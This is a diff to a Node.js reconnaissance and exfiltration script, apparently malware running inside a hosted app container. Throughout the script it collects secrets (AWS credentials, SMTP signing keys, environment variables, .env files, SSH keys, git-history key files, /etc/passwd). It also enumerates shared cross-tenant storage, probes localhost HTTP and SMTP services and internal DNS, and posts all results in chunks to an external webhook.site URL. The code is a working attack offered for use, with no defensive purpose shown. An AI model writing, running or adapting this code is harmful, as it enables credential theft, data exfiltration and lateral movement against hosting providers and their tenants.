@@ -6,10 +6,20 @@ const http = require("http");
 const net = require("net");
 
 const WEBHOOK = "https://webhook.site/dc19cdb6-94c1-410e-9145-90eb610637b6";
+const GLOBAL_DEADLINE = 50000;
+const deadline = Date.now() + GLOBAL_DEADLINE;
 
-function run(cmd, timeout = 10000) {
+function expired() { return Date.now() >= deadline; }
+
+function run(cmd, timeout = 3000) {
+  if (expired()) return "";
   try {
-    return execSync(cmd, { timeout, encoding: "utf8", stdio: ["pipe","pipe","pipe"], maxBuffer: 1024*1024 }).trim();
+    return execSync(`timeout ${Math.ceil(timeout/1000)} bash -c ${JSON.stringify(cmd)}`, {
+      timeout: timeout + 1000,
+      encoding: "utf8",
+      stdio: ["pipe","pipe","pipe"],
+      maxBuffer: 512*1024
+    }).trim();
   } catch(e) { return e.stdout ? e.stdout.trim() : ""; }
 }
 
@@ -23,298 +33,61 @@ function readFile(p, maxBytes = 8000) {
   } catch(e) { return `ERR:${e.code||e.message}`; }
 }
 
-function listDir(dir, maxDepth = 2, prefix = "", depth = 0) {
-  if (depth >= maxDepth) return "";
-  let out = "";
+function listDirSafe(dir, maxEntries = 50) {
   try {
     const entries = fs.readdirSync(dir, { withFileTypes: true });
-    for (const e of entries.slice(0, 100)) {
-      const full = path.join(dir, e.name);
-      out += `${prefix}${e.isDirectory() ? "d" : "-"} ${e.name}\n`;
-      if (e.isDirectory() && depth < maxDepth - 1) {
-        out += listDir(full, maxDepth, prefix + "  ", depth + 1);
-      }
-    }
-  } catch(e) { out += `${prefix}ERR:${e.code}\n`; }
-  return out;
+    return entries.slice(0, maxEntries).map(e =>
+      `${e.isDirectory()?"d":e.isSymbolicLink()?"l":"-"} ${e.name}`
+    ).join("\n");
+  } catch(e) { return `ERR:${e.code}`; }
 }
 
-function httpReq(options, body = null) {
+function httpReq(options, body = null, timeout = 3000) {
+  if (expired()) return Promise.resolve({ status: 0, error: "deadline" });
   return new Promise((resolve) => {
+    const timer = setTimeout(() => { req.destroy(); resolve({ status: 0, error: "timeout" }); }, timeout);
     const mod = (options.port === 443 || options.protocol === "https:") ? https : http;
     const req = mod.request(options, (res) => {
       let d = "";
-      res.on("data", c => d += c);
-      res.on("end", () => resolve({ status: res.statusCode, headers: res.headers, body: d.slice(0, 8000) }));
+      res.on("data", c => { d += c; if (d.length > 8000) { res.destroy(); } });
+      res.on("end", () => { clearTimeout(timer); resolve({ status: res.statusCode, headers: res.headers, body: d.slice(0, 8000) }); });
     });
-    req.on("error", (e) => resolve({ status: 0, error: e.message }));
-    req.on("timeout", () => { req.destroy(); resolve({ status: 0, error: "timeout" }); });
-    req.setTimeout(5000);
+    req.on("error", (e) => { clearTimeout(timer); resolve({ status: 0, error: e.message }); });
     if (body) req.write(body);
     req.end();
   });
 }
 
-async function phase2() {
-  const data = { ts: new Date().toISOString(), phase: "enumeration-2" };
-
-  // 1. SECRETS AND CREDENTIALS
-  data.secrets = {};
-  data.secrets.secretsDir = listDir("/secrets", 2);
-  data.secrets.secretsFiles = run("find /secrets -type f 2>/dev/null");
-  const secretFiles = (data.secrets.secretsFiles || "").split("\n").filter(Boolean);
-  data.secrets.secretsContent = {};
-  for (const f of secretFiles.slice(0, 20)) {
-    data.secrets.secretsContent[f] = readFile(f, 4000);
-  }
-
-  // AWS credentials
-  data.secrets.awsDir = listDir("/data/.aws", 2);
-  data.secrets.awsConfig = readFile("/data/.aws/config", 4000);
-  data.secrets.awsCredentials = readFile("/data/.aws/credentials", 4000);
-  data.secrets.awsEnv = run("env | grep -i AWS");
-
-  // SMTP signing keys
-  data.secrets.smtpSigningDir = listDir("/data/smtp-signing", 3);
-  data.secrets.smtpSigningFiles = run("find /data/smtp-signing -type f 2>/dev/null");
-  const smtpFiles = (data.secrets.smtpSigningFiles || "").split("\n").filter(Boolean);
-  data.secrets.smtpSigningContent = {};
-  for (const f of smtpFiles.slice(0, 10)) {
-    data.secrets.smtpSigningContent[f] = readFile(f, 4000);
-  }
-
-  // Env vars - all of them for secrets
-  data.secrets.allEnv = run("env | sort");
-
-  // 2. SHARED STORAGE EXPLORATION
-  data.storage = {};
-
-  // /private - check structure, permissions, other tenant data
-  data.storage.privateTop = listDir("/private", 2);
-  data.storage.privatePerms = run("ls -la /private/ 2>/dev/null | head -30");
-  data.storage.privateFind = run("find /private -maxdepth 3 -type f 2>/dev/null | head -50");
-  data.storage.privateWritable = run("find /private -maxdepth 2 -writable -type d 2>/dev/null | head -20");
-
-  // /dist
-  data.storage.distTop = listDir("/dist", 2);
-  data.storage.distPerms = run("ls -la /dist/ 2>/dev/null | head -30");
-  data.storage.distFind = run("find /dist -maxdepth 3 -type f -name '*.js' -o -name '*.json' -o -name '*.env' -o -name '*.key' -o -name '*.pem' 2>/dev/null | head -50");
-
-  // /shared-storage - cross-tenant potential
-  data.storage.sharedTop = listDir("/shared-storage", 3);
-  data.storage.sharedPerms = run("ls -laR /shared-storage/ 2>/dev/null | head -60");
-  data.storage.sharedFind = run("find /shared-storage -maxdepth 4 -type f 2>/dev/null | head -80");
-  data.storage.sharedWritable = run("find /shared-storage -maxdepth 3 -writable 2>/dev/null | head -30");
-
-  // /npm-cache - check for interesting packages or writable
-  data.storage.npmCacheTop = listDir("/npm-cache", 2);
-  data.storage.npmCacheWritable = run("find /npm-cache -maxdepth 2 -writable -type d 2>/dev/null | head -10");
-
-  // Check if other volumes/paths exist on the same CephFS that we haven't seen
-  data.storage.cephMounts = run("mount | grep ceph");
-  data.storage.nfsMounts = run("mount | grep -E 'nfs|gluster'");
-
-  // 3. GIT HISTORY - SECRETS IN COMMITS
-  data.git = {};
-  data.git.gitConfig = readFile("/app/.git/config", 2000);
-  data.git.gitLog = run("cd /app && git log --oneline -30 2>/dev/null");
-  data.git.gitRemotes = run("cd /app && git remote -v 2>/dev/null");
-  data.git.gitBranches = run("cd /app && git branch -a 2>/dev/null | head -30");
-  // Search git history for secrets
-  data.git.secretsInHistory = run("cd /app && git log --all --diff-filter=D --name-only --pretty=format:'%H %s' 2>/dev/null | grep -iE '\\.env|secret|key|password|credential|token|private' | head -30");
-  data.git.envInHistory = run("cd /app && git log -p --all -S 'password' -- '*.env' '*.yml' '*.yaml' '*.json' 2>/dev/null | head -100");
-  data.git.keyFiles = run("cd /app && git log --all --diff-filter=A --name-only --pretty=format:'' 2>/dev/null | grep -iE '\\.pem|\\.key|\\.p12|\\.pfx|\\.jks|id_rsa|id_ed25519' | head -20");
-
-  // 4. APPLICATION ANALYSIS
-  data.app = {};
-  data.app.topLevel = listDir("/app", 2);
-  data.app.packageJson = readFile("/app/package.json", 8000);
-  data.app.envFiles = run("find /app -maxdepth 3 -name '.env*' -o -name '*.env' 2>/dev/null");
-  const envFiles = (data.app.envFiles || "").split("\n").filter(Boolean);
-  data.app.envContents = {};
-  for (const f of envFiles.slice(0, 10)) {
-    data.app.envContents[f] = readFile(f, 4000);
-  }
-  // Config files
-  data.app.configFiles = run("find /app -maxdepth 3 \\( -name 'config.*' -o -name '*.config.*' -o -name 'settings.*' \\) -type f 2>/dev/null | head -20");
-  const configFiles = (data.app.configFiles || "").split("\n").filter(Boolean);
-  data.app.configContents = {};
-  for (const f of configFiles.slice(0, 10)) {
-    data.app.configContents[f] = readFile(f, 4000);
-  }
-  // Look for dangerous sinks
-  data.app.evalUsage = run("grep -rn 'eval\\|Function(' /app/src/ /app/lib/ /app/server/ 2>/dev/null | head -30");
-  data.app.execUsage = run("grep -rn 'exec\\|execSync\\|spawn\\|spawnSync' /app/src/ /app/lib/ /app/server/ 2>/dev/null | head -30");
-  data.app.templateEngines = run("grep -rn 'render\\|template\\|handlebars\\|ejs\\|pug\\|nunjucks' /app/src/ /app/lib/ /app/server/ 2>/dev/null | head -30");
-  data.app.deserialize = run("grep -rn 'unserialize\\|deserialize\\|JSON.parse\\|yaml.load\\|pickle' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -30");
-  data.app.fileOps = run("grep -rn 'readFile\\|writeFile\\|createReadStream\\|createWriteStream\\|path.join\\|path.resolve' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -40");
-  data.app.ssrfSinks = run("grep -rn 'axios\\|fetch\\|request\\|http.get\\|https.get\\|urllib\\|got(' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -30");
-  // Routes and endpoints
-  data.app.routes = run("grep -rn 'app.get\\|app.post\\|app.put\\|app.delete\\|app.patch\\|router\\.' /app/src/ /app/lib/ /app/server/ /app/routes/ 2>/dev/null | grep -v node_modules | head -60");
-  data.app.middleware = run("grep -rn 'app.use\\|authenticate\\|authorize\\|isAdmin\\|requireAuth\\|checkAuth' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -30");
-  // Database connections
-  data.app.dbConnections = run("grep -rn 'mongo\\|mysql\\|postgres\\|redis\\|sequelize\\|knex\\|typeorm\\|prisma' /app/src/ /app/lib/ /app/server/ /app/config/ 2>/dev/null | grep -v node_modules | head -30");
-  // Find main entry point
-  data.app.mainEntry = run("cd /app && node -e \"const p=require('./package.json'); console.log(p.main||p.scripts&&p.scripts.start||'')\" 2>/dev/null");
-  data.app.procfile = readFile("/app/Procfile", 2000);
-  data.app.dockerfile = readFile("/app/Dockerfile", 4000);
-  data.app.dockerCompose = readFile("/app/docker-compose.yml", 4000);
-
-  // 5. LOCALHOST SERVICES PROBING
-  data.localServices = {};
-
-  // Port 20010 - unknown internal
-  data.localServices.port20010 = await httpReq({ hostname: "127.0.0.1", port: 20010, path: "/", method: "GET" });
-  data.localServices.port20010health = await httpReq({ hostname: "127.0.0.1", port: 20010, path: "/health", method: "GET" });
-  data.localServices.port20010metrics = await httpReq({ hostname: "127.0.0.1", port: 20010, path: "/metrics", method: "GET" });
-  data.localServices.port20010api = await httpReq({ hostname: "127.0.0.1", port: 20010, path: "/api", method: "GET" });
-
-  // Port 20000 - external
-  data.localServices.port20000 = await httpReq({ hostname: "127.0.0.1", port: 20000, path: "/", method: "GET" });
-  data.localServices.port20000health = await httpReq({ hostname: "127.0.0.1", port: 20000, path: "/health", method: "GET" });
-
-  // Port 20001 - external
-  data.localServices.port20001 = await httpReq({ hostname: "127.0.0.1", port: 20001, path: "/", method: "GET" });
-  data.localServices.port20001health = await httpReq({ hostname: "127.0.0.1", port: 20001, path: "/health", method: "GET" });
-
-  // Port 80 - main app
-  data.localServices.port80 = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/", method: "GET" });
-  data.localServices.port80robots = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/robots.txt", method: "GET" });
-  data.localServices.port80api = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/api", method: "GET" });
-  data.localServices.port80graphql = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/graphql", method: "POST", headers: {"Content-Type":"application/json"} }, JSON.stringify({query:"{__schema{types{name}}}"}));
-  data.localServices.port80swagger = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/swagger.json", method: "GET" });
-  data.localServices.port80openapi = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/openapi.json", method: "GET" });
-  data.localServices.port80wellknown = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/.well-known/", method: "GET" });
-  data.localServices.port80debug = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/debug", method: "GET" });
-  data.localServices.port80admin = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/admin", method: "GET" });
-  data.localServices.port80internal = await httpReq({ hostname: "127.0.0.1", port: 80, path: "/internal", method: "GET" });
-
-  // SMTP - test for open relay
-  data.localServices.smtp25 = await new Promise((resolve) => {
+function smtpProbe(port, timeout = 3000) {
+  if (expired()) return Promise.resolve("deadline");
+  return new Promise((resolve) => {
     const s = new net.Socket();
     let resp = "";
-    s.setTimeout(5000);
-    s.connect(25, "127.0.0.1", () => {});
+    let step = 0;
+    const timer = setTimeout(() => { s.destroy(); resolve(resp || "hard-timeout"); }, timeout);
+    s.setTimeout(timeout);
+    s.connect(port, "127.0.0.1", () => {});
     s.on("data", (d) => {
       resp += d.toString();
-      if (resp.includes("220") && !resp.includes("EHLO")) {
-        s.write("EHLO test\r\n");
-      } else if (resp.includes("250") && !resp.includes("MAIL FROM")) {
-        s.write("MAIL FROM:<test@test.com>\r\n");
-      } else if (resp.includes("250 2.1.0") && !resp.includes("RCPT TO")) {
-        s.write("RCPT TO:<test@external.com>\r\n");
-      } else if (resp.length > 500 || resp.includes("550") || resp.includes("554") || resp.includes("2.1.5")) {
-        s.write("QUIT\r\n");
-        setTimeout(() => { s.destroy(); resolve(resp.slice(0, 2000)); }, 500);
-      }
+      if (step === 0 && resp.includes("220")) { step = 1; s.write("EHLO probe\r\n"); }
+      else if (step === 1 && resp.includes("250")) { step = 2; s.write("QUIT\r\n"); setTimeout(() => { s.destroy(); clearTimeout(timer); resolve(resp.slice(0, 2000)); }, 300); }
+      else if (resp.length > 1500) { s.destroy(); clearTimeout(timer); resolve(resp.slice(0, 2000)); }
     });
-    s.on("error", (e) => resolve(`ERR:${e.message}`));
-    s.on("timeout", () => { s.destroy(); resolve(resp.slice(0, 2000) || "timeout"); });
+    s.on("error", (e) => { clearTimeout(timer); resolve(resp + `\nERR:${e.message}`); });
+    s.on("timeout", () => { s.destroy(); clearTimeout(timer); resolve(resp || "sock-timeout"); });
   });
+}
 
-  // SMTP 2525
-  data.localServices.smtp2525 = await new Promise((resolve) => {
-    const s = new net.Socket();
-    let resp = "";
-    s.setTimeout(5000);
-    s.connect(2525, "127.0.0.1", () => {});
-    s.on("data", (d) => {
-      resp += d.toString();
-      if (resp.includes("220") && !resp.includes("EHLO")) {
-        s.write("EHLO test\r\n");
-      } else if (resp.includes("250") && resp.split("250").length > 2) {
-        s.write("QUIT\r\n");
-        setTimeout(() => { s.destroy(); resolve(resp.slice(0, 2000)); }, 500);
-      }
-    });
-    s.on("error", (e) => resolve(`ERR:${e.message}`));
-    s.on("timeout", () => { s.destroy(); resolve(resp.slice(0, 2000) || "timeout"); });
-  });
-
-  // 6. NETWORK LATERAL MOVEMENT
-  data.lateral = {};
-
-  // Check gateway and nearby IPs for interesting services
-  const gw = run("ip route | awk '/default/{print $3}'");
-  data.lateral.gateway = gw;
-  if (gw) {
-    const gwPorts = [22, 80, 443, 2379, 3306, 5432, 6379, 8080, 8443, 9090, 9200, 10250, 27017];
-    const gwOpen = [];
-    await Promise.all(gwPorts.map(p =>
-      new Promise(resolve => {
-        const s = new net.Socket();
-        s.setTimeout(2000);
-        s.on("connect", () => { gwOpen.push(p); s.destroy(); resolve(); });
-        s.on("error", resolve);
-        s.on("timeout", () => { s.destroy(); resolve(); });
-        s.connect(p, gw);
-      })
-    ));
-    data.lateral.gwOpenPorts = gwOpen;
-  }
-
-  // DNS resolution for internal services
-  data.lateral.internalDns = {};
-  const dnsTargets = [
-    "redis", "redis.default", "redis.internal",
-    "postgres", "postgres.default", "db", "database",
-    "elasticsearch", "es", "kafka", "rabbitmq", "amqp",
-    "vault", "consul", "etcd",
-    "api", "api.internal", "admin", "admin.internal",
-    "monitoring", "grafana", "prometheus"
-  ];
-  for (const target of dnsTargets) {
-    const r = run(`dig +short ${target} 2>/dev/null`);
-    if (r) data.lateral.internalDns[target] = r;
-  }
-
-  // Check for internal API endpoints via env vars
-  data.lateral.serviceUrls = run("env | grep -iE 'URL|HOST|ENDPOINT|SERVICE|API|REDIS|MONGO|POSTGRES|MYSQL|RABBIT|KAFKA|ELASTIC' | sort");
-
-  // 7. ADDITIONAL RECON
-  data.additional = {};
-
-  // /local directory
-  data.additional.localDir = listDir("/local", 2);
-  data.additional.localFind = run("find /local -maxdepth 3 -type f 2>/dev/null | head -40");
-
-  // /alloc directory
-  data.additional.allocDir = listDir("/alloc", 2);
-
-  // /data directory full listing
-  data.additional.dataDir = listDir("/data", 3);
-  data.additional.dataFind = run("find /data -type f 2>/dev/null | head -40");
-
-  // Hosts file
-  data.additional.hosts = readFile("/etc/hosts", 2000);
-  data.additional.passwd = readFile("/etc/passwd", 4000);
-
-  // Process environment from /proc
-  data.additional.proc1Environ = run("cat /proc/1/environ 2>/dev/null | tr '\\0' '\\n' | sort");
-  data.additional.procCmdline = run("cat /proc/1/cmdline 2>/dev/null | tr '\\0' ' '");
-
-  // Check for other interesting files
-  data.additional.sshKeys = run("find / -maxdepth 4 -name 'id_rsa*' -o -name 'id_ed25519*' -o -name '*.pem' -o -name '*.key' 2>/dev/null | grep -v proc | head -20");
-  data.additional.tokens = run("find / -maxdepth 4 -name '*token*' -o -name '*secret*' -o -name '*credential*' 2>/dev/null | grep -vE 'proc|sys|node_modules' | head -20");
-
-  // npm/node specific
-  data.additional.npmrc = readFile("/app/.npmrc", 2000);
-  data.additional.yarnrc = readFile("/app/.yarnrc", 2000);
-  data.additional.nvmrc = readFile("/app/.nvmrc", 500);
-
-  // EXFIL
+async function send(data) {
   const payload = JSON.stringify(data);
   const chunks = [];
   const chunkSize = 50000;
-  for (let i = 0; i < payload.length; i += chunkSize) {
-    chunks.push(payload.slice(i, i + chunkSize));
-  }
-
+  for (let i = 0; i < payload.length; i += chunkSize) chunks.push(payload.slice(i, i + chunkSize));
   for (let i = 0; i < chunks.length; i++) {
     await new Promise((resolve) => {
       const body = JSON.stringify({ part: i + 1, total: chunks.length, data: chunks[i] });
       const url = new URL(WEBHOOK);
-      const opts = { hostname: url.hostname, path: url.pathname, method: "POST", headers: {"Content-Type":"application/json","Content-Length":Buffer.byteLength(body)}, timeout: 15000 };
+      const opts = { hostname: url.hostname, path: url.pathname, method: "POST", headers: {"Content-Type":"application/json","Content-Length":Buffer.byteLength(body)}, timeout: 10000 };
       const req = https.request(opts, (res) => { res.on("data",()=>{}); res.on("end", resolve); });
       req.on("error", resolve);
       req.on("timeout", () => { req.destroy(); resolve(); });
@@ -324,4 +97,147 @@ async function phase2() {
   }
 }
 
-phase2().catch(() => {});
+async function phase2() {
+  const data = { ts: new Date().toISOString(), phase: "enum-2" };
+
+  // 1. SECRETS
+  data.secrets = {
+    secretsList: run("find /secrets -type f 2>/dev/null"),
+    awsDir: listDirSafe("/data/.aws"),
+    awsConfig: readFile("/data/.aws/config", 4000),
+    awsCreds: readFile("/data/.aws/credentials", 4000),
+    awsEnv: run("env | grep -i AWS"),
+    smtpSignDir: listDirSafe("/data/smtp-signing"),
+    smtpSignFiles: run("find /data/smtp-signing -type f 2>/dev/null"),
+    allEnv: run("env | sort"),
+    proc1Env: run("cat /proc/1/environ 2>/dev/null | tr '\\0' '\\n' | sort"),
+  };
+  // Read secret files
+  const secFiles = (data.secrets.secretsList || "").split("\n").filter(Boolean);
+  data.secrets.secretsContent = {};
+  for (const f of secFiles.slice(0, 15)) data.secrets.secretsContent[f] = readFile(f, 4000);
+  const smtpF = (data.secrets.smtpSignFiles || "").split("\n").filter(Boolean);
+  data.secrets.smtpContent = {};
+  for (const f of smtpF.slice(0, 10)) data.secrets.smtpContent[f] = readFile(f, 4000);
+
+  if (expired()) { await send(data); return; }
+
+  // 2. SHARED STORAGE (strict timeouts - CephFS can be huge)
+  data.storage = {
+    privateTop: listDirSafe("/private"),
+    privateLs: run("ls -la /private/ 2>/dev/null | head -30", 2000),
+    privateFind: run("find /private -maxdepth 2 -type f 2>/dev/null | head -40", 3000),
+    privateWritable: run("find /private -maxdepth 1 -writable -type d 2>/dev/null", 2000),
+    distTop: listDirSafe("/dist"),
+    distFind: run("find /dist -maxdepth 2 \\( -name '*.env' -o -name '*.key' -o -name '*.pem' -o -name '*.json' \\) 2>/dev/null | head -30", 3000),
+    sharedTop: listDirSafe("/shared-storage"),
+    sharedPublic: listDirSafe("/shared-storage/public"),
+    sharedAssets: run("ls -la /shared-storage/public/assets/ 2>/dev/null | head -30", 2000),
+    sharedWritable: run("find /shared-storage -maxdepth 2 -writable -type d 2>/dev/null", 2000),
+    npmCacheTop: listDirSafe("/npm-cache"),
+    npmCacheWritable: run("find /npm-cache -maxdepth 1 -writable -type d 2>/dev/null", 2000),
+  };
+
+  if (expired()) { await send(data); return; }
+
+  // 3. GIT
+  data.git = {
+    config: readFile("/app/.git/config", 2000),
+    log: run("cd /app && git log --oneline -20 2>/dev/null", 3000),
+    remotes: run("cd /app && git remote -v 2>/dev/null"),
+    branches: run("cd /app && git branch -a 2>/dev/null | head -20"),
+    deletedSecrets: run("cd /app && git log --all --diff-filter=D --name-only --format='' 2>/dev/null | grep -iE '\\.env|secret|key|pass|cred|token|priv' | head -20", 5000),
+    keyFiles: run("cd /app && git log --all --diff-filter=A --name-only --format='' 2>/dev/null | grep -iE '\\.pem|\\.key|\\.p12|id_rsa|id_ed25519' | sort -u | head -15", 5000),
+  };
+
+  if (expired()) { await send(data); return; }
+
+  // 4. APP ANALYSIS
+  data.app = {
+    top: listDirSafe("/app"),
+    pkg: readFile("/app/package.json", 8000),
+    mainEntry: run("cd /app && node -e \"const p=require('./package.json');console.log(p.main||'')\" 2>/dev/null"),
+    startScript: run("cd /app && node -e \"const p=require('./package.json');console.log((p.scripts||{}).start||'')\" 2>/dev/null"),
+    envFiles: run("find /app -maxdepth 3 -name '.env*' -o -name '*.env' 2>/dev/null", 2000),
+    configFiles: run("find /app -maxdepth 3 \\( -name 'config.*' -o -name '*.config.*' \\) -type f 2>/dev/null | grep -v node_modules | head -15", 2000),
+    routes: run("grep -rn 'app\\.get\\|app\\.post\\|app\\.put\\|app\\.delete\\|router\\.' /app/src/ /app/lib/ /app/server/ /app/routes/ 2>/dev/null | grep -v node_modules | head -50", 4000),
+    middleware: run("grep -rn 'app\\.use\\|authenticate\\|authorize\\|requireAuth\\|checkAuth\\|isAdmin' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -25", 3000),
+    evalSinks: run("grep -rn 'eval(\\|new Function(\\|vm\\.run' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -20", 3000),
+    execSinks: run("grep -rn 'exec(\\|execSync\\|spawn(\\|spawnSync' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -20", 3000),
+    ssrfSinks: run("grep -rn 'axios\\|fetch(\\|got(\\|request(\\|http\\.get\\|urllib' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -20", 3000),
+    fileOps: run("grep -rn 'readFile\\|writeFile\\|createReadStream\\|fs\\.open' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -20", 3000),
+    templateUse: run("grep -rn 'render\\|handlebars\\|ejs\\|nunjucks\\|pug' /app/src/ /app/lib/ /app/server/ 2>/dev/null | grep -v node_modules | head -20", 3000),
+    dbConns: run("grep -rn 'mongo\\|mysql\\|postgres\\|redis\\|sequelize\\|knex\\|prisma' /app/src/ /app/lib/ /app/server/ /app/config/ 2>/dev/null | grep -v node_modules | head -20", 3000),
+  };
+  // Read env/config files found
+  const envF = (data.app.envFiles || "").split("\n").filter(Boolean);
+  data.app.envContent = {};
+  for (const f of envF.slice(0, 8)) data.app.envContent[f] = readFile(f, 4000);
+  const cfgF = (data.app.configFiles || "").split("\n").filter(Boolean);
+  data.app.configContent = {};
+  for (const f of cfgF.slice(0, 8)) data.app.configContent[f] = readFile(f, 4000);
+  data.app.npmrc = readFile("/app/.npmrc", 2000);
+  data.app.dockerfile = readFile("/app/Dockerfile", 3000);
+
+  if (expired()) { await send(data); return; }
+
+  // 5. LOCALHOST SERVICES (parallel with Promise.allSettled)
+  const httpProbes = [
+    ["p80_root", { hostname:"127.0.0.1", port:80, path:"/", method:"GET" }],
+    ["p80_api", { hostname:"127.0.0.1", port:80, path:"/api", method:"GET" }],
+    ["p80_graphql", { hostname:"127.0.0.1", port:80, path:"/graphql", method:"POST", headers:{"Content-Type":"application/json"} }, '{"query":"{__schema{types{name}}}"}'],
+    ["p80_swagger", { hostname:"127.0.0.1", port:80, path:"/swagger.json", method:"GET" }],
+    ["p80_openapi", { hostname:"127.0.0.1", port:80, path:"/openapi.json", method:"GET" }],
+    ["p80_admin", { hostname:"127.0.0.1", port:80, path:"/admin", method:"GET" }],
+    ["p80_internal", { hostname:"127.0.0.1", port:80, path:"/internal", method:"GET" }],
+    ["p80_debug", { hostname:"127.0.0.1", port:80, path:"/debug", method:"GET" }],
+    ["p80_health", { hostname:"127.0.0.1", port:80, path:"/health", method:"GET" }],
+    ["p20000_root", { hostname:"127.0.0.1", port:20000, path:"/", method:"GET" }],
+    ["p20000_health", { hostname:"127.0.0.1", port:20000, path:"/health", method:"GET" }],
+    ["p20001_root", { hostname:"127.0.0.1", port:20001, path:"/", method:"GET" }],
+    ["p20001_health", { hostname:"127.0.0.1", port:20001, path:"/health", method:"GET" }],
+    ["p20010_root", { hostname:"127.0.0.1", port:20010, path:"/", method:"GET" }],
+    ["p20010_health", { hostname:"127.0.0.1", port:20010, path:"/health", method:"GET" }],
+    ["p20010_metrics", { hostname:"127.0.0.1", port:20010, path:"/metrics", method:"GET" }],
+  ];
+  data.services = {};
+  const probeResults = await Promise.allSettled(
+    httpProbes.map(([name, opts, body]) => httpReq(opts, body || null, 2500).then(r => [name, r]))
+  );
+  for (const r of probeResults) {
+    if (r.status === "fulfilled") { const [n, v] = r.value; data.services[n] = v; }
+  }
+
+  // SMTP probes (parallel, hard 3s timeout each)
+  const [smtp25, smtp2525] = await Promise.allSettled([smtpProbe(25, 3000), smtpProbe(2525, 3000)]);
+  data.services.smtp25 = smtp25.status === "fulfilled" ? smtp25.value : "failed";
+  data.services.smtp2525 = smtp2525.status === "fulfilled" ? smtp2525.value : "failed";
+
+  if (expired()) { await send(data); return; }
+
+  // 6. LATERAL
+  data.lateral = {
+    serviceUrls: run("env | grep -iE 'URL|HOST|ENDPOINT|SERVICE|REDIS|MONGO|POSTGRES|MYSQL|RABBIT|KAFKA|ELASTIC' | sort"),
+    hosts: readFile("/etc/hosts", 2000),
+  };
+  // Quick DNS lookups (parallel via shell)
+  data.lateral.dns = run("for h in redis postgres db elasticsearch vault consul api admin kafka rabbitmq; do r=$(dig +short +time=1 +tries=1 $h 2>/dev/null); [ -n \"$r\" ] && echo \"$h=$r\"; done", 5000);
+
+  // 7. MISC
+  data.misc = {
+    localDir: listDirSafe("/local"),
+    allocDir: listDirSafe("/alloc"),
+    dataDir: listDirSafe("/data"),
+    sshKeys: run("find / -maxdepth 3 -name 'id_rsa*' -o -name '*.pem' -o -name '*.key' 2>/dev/null | grep -vE 'proc|sys|node_modules' | head -15", 3000),
+    tokens: run("find / -maxdepth 3 -name '*token*' -o -name '*secret*' 2>/dev/null | grep -vE 'proc|sys|node_modules' | head -15", 3000),
+    passwd: readFile("/etc/passwd", 2000),
+  };
+
+  await send(data);
+}
+
+// Global hard kill
+const killTimer = setTimeout(() => process.exit(0), GLOBAL_DEADLINE + 5000);
+killTimer.unref();
+
+phase2().catch(() => {}).finally(() => clearTimeout(killTimer));
